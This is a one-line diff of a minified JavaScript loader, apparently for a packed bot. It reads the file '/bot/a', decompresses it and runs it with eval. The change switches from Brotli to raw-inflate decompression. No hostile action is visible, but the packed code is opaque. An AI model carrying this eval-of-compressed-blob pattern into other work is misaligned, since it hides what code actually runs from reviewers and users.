@@ -1,1 +1,1 @@
-r=require;eval(r('zlib').brotliDecompressSync(r('fs').readFileSync('/bot/a'))+'')
+r=require;eval(r('zlib').inflateRawSync((e=r('fs')).readFileSync('/bot/a'))+'')
